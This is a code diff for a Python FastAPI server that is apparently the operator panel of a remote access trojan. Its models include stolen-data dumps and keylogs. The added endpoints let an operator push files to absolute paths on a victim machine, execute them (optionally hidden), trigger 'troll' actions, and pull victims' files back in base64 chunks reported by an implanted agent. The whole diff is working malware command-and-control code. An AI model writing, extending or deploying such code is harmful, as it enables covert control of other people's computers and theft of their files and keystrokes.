@@ -7,13 +7,13 @@ load_dotenv()
 
 from fastapi import (FastAPI, Request, Form, WebSocket, WebSocketDisconnect,
                      Header, HTTPException, Depends, UploadFile, File)
-from fastapi.responses import HTMLResponse, RedirectResponse
+from fastapi.responses import HTMLResponse, RedirectResponse, FileResponse
 from fastapi.staticfiles import StaticFiles
 from fastapi.templating import Jinja2Templates
 from starlette.middleware.sessions import SessionMiddleware
 from sqlalchemy.orm import Session as OrmSession
 
-from .db import Base, engine, SessionLocal, AgentSession, Task, StealDump, Keylog
+from .db import Base, engine, SessionLocal, AgentSession, Task, StealDump, Keylog, FileBlob, Event
 
 Base.metadata.create_all(bind=engine)
 
@@ -244,3 +244,91 @@ async def ws_op(ws: WebSocket, sid: str):
         pass
     finally:
         OPS.get(sid, set()).discard(ws)
+
+# <<WU ---------------- endpoints nuevos ----------------
+import shutil as _sh, os as _os, uuid as _uuid
+UPLOAD_DIR = _os.path.join(_os.getcwd(), "uploads")
+_os.makedirs(UPLOAD_DIR, exist_ok=True)
+
+def _ev(db, sid, kind, text):
+    db.add(Event(session_id=sid, kind=kind, text=str(text)[:2000])); db.commit()
+
+@app.get("/api/session/{sid}/events")
+def api_events(sid: str, request: Request, db: OrmSession = Depends(get_db)):
+    require_op(request)
+    rows = db.query(Event).filter(Event.session_id == sid).order_by(Event.id.desc()).limit(300).all()
+    return [{"kind": r.kind, "text": r.text, "t": r.created.isoformat()} for r in reversed(rows)]
+
+@app.post("/api/session/{sid}/upload2")
+async def api_upload2(sid: str, request: Request, path: str = Form(""),
+                      file: UploadFile = File(...), db: OrmSession = Depends(get_db)):
+    """Sube a ruta absoluta en la victima. Sin limite de 6MB: parte en chunks."""
+    require_op(request)
+    data = await file.read()
+    fid = _uuid.uuid4().hex
+    d = _os.path.join(UPLOAD_DIR, fid); _os.makedirs(d, exist_ok=True)
+    (Path(d) / file.filename).write_bytes(data)
+    tgt = (path.rstrip("\\/") + "/" + file.filename) if path else file.filename
+    CH = 512_000
+    total = max(1, (len(data) + CH - 1) // CH)
+    for i in range(total):
+        chunk = base64.b64encode(data[i*CH:(i+1)*CH]).decode()
+        db.add(Task(session_id=sid, type="file_put_chunk",
+                    cmd=json.dumps({"uid": fid, "idx": i, "total": total, "path": tgt, "b64": chunk})))
+    db.commit()
+    _ev(db, sid, "upload", f"{file.filename} -> {tgt} ({len(data)}B, {total} chunks)")
+    return {"ok": True, "chunks": total, "target": tgt}
+
+@app.post("/api/session/{sid}/exec")
+def api_exec(sid: str, payload: dict, request: Request, db: OrmSession = Depends(get_db)):
+    require_op(request)
+    t = Task(session_id=sid, type="file_exec",
+             cmd=json.dumps({"path": payload.get("path",""), "args": payload.get("args",""),
+                             "hidden": payload.get("hidden", False)}))
+    db.add(t); db.commit()
+    _ev(db, sid, "exec", payload.get("path","")); return {"id": t.id}
+
+@app.post("/api/session/{sid}/troll")
+def api_troll(sid: str, payload: dict, request: Request, db: OrmSession = Depends(get_db)):
+    require_op(request)
+    t = Task(session_id=sid, type="troll", cmd=json.dumps(payload)); db.add(t); db.commit()
+    _ev(db, sid, "troll", payload.get("action","")); return {"id": t.id}
+
+@app.post("/api/session/{sid}/fetch")
+def api_fetch(sid: str, payload: dict, request: Request, db: OrmSession = Depends(get_db)):
+    require_op(request)
+    p = payload.get("path",""); f = FileBlob(session_id=sid, name=_os.path.basename(p), path=p)
+    db.add(f); db.commit(); db.refresh(f)
+    db.add(Task(session_id=sid, type="file_pull", cmd=json.dumps({"fid": f.id, "path": p}))); db.commit()
+    return {"id": f.id}
+
+@app.get("/api/session/{sid}/files")
+def api_files(sid: str, request: Request, db: OrmSession = Depends(get_db)):
+    require_op(request)
+    rows = db.query(FileBlob).filter(FileBlob.session_id == sid).order_by(FileBlob.id.desc()).all()
+    return [{"id": r.id, "name": r.name, "path": r.path, "size": r.size, "status": r.status,
+             "t": r.created.isoformat()} for r in rows]
+
+@app.get("/api/session/{sid}/file/{fid}")
+def api_file_get(sid: str, fid: int, request: Request, db: OrmSession = Depends(get_db)):
+    require_op(request)
+    r = db.get(FileBlob, fid)
+    if not r or r.status != "done": raise HTTPException(404, "no listo")
+    src = _os.path.join(UPLOAD_DIR, f"{sid}_{fid}")
+    return FileResponse(src, filename=r.name)
+
+@app.post("/api/agent/chunk")
+def api_agent_chunk(payload: dict, x_agent_token: str = Header(None), db: OrmSession = Depends(get_db)):
+    require_agent(x_agent_token)
+    fid = int(payload.get("fid", 0)); r = db.get(FileBlob, fid)
+    if not r: return {"ok": False}
+    part = Path(UPLOAD_DIR) / f"{r.session_id}_{fid}.part{int(payload.get('idx',0))}"
+    part.write_bytes(base64.b64decode(payload.get("b64", "")))
+    if payload.get("last"):
+        dst = Path(UPLOAD_DIR) / f"{r.session_id}_{fid}"
+        with open(dst, "wb") as out:
+            for i in range(int(payload.get("total", 1))):
+                pp = Path(UPLOAD_DIR) / f"{r.session_id}_{fid}.part{i}"
+                if pp.exists(): out.write(pp.read_bytes()); pp.unlink()
+        r.size = dst.stat().st_size; r.status = "done"; db.commit()
+    return {"ok": True}
